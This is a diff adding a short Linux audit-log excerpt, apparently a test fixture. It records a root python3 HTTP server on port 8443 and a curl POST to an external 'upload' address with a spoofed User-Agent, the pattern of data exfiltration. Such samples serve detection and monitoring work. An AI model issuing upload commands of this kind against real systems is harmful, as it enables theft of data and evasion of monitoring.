@@ -1,0 +1,4 @@
+type=SYSCALL msg=audit(1717323869.404:621): arch=c000003e syscall=59 success=yes pid=18511 ppid=18442 auid=1002 uid=0 gid=0 euid=0 exe="/usr/bin/python3" comm="python3" key="exec"
+type=EXECVE msg=audit(1717323869.404:621): argc=4 a0="python3" a1="-m" a2="http.server" a3="8443"
+type=SYSCALL msg=audit(1717323882.119:622): arch=c000003e syscall=59 success=yes pid=18544 ppid=18442 auid=1002 uid=1002 gid=1002 euid=1002 exe="/usr/bin/curl" comm="curl" key="exec"
+type=EXECVE msg=audit(1717323882.119:622): argc=7 a0="curl" a1="-X" a2="POST" a3="https://198.51.100.77/upload" a4="-H" a5="User-Agent: python-requests/2.31" a6="-F"
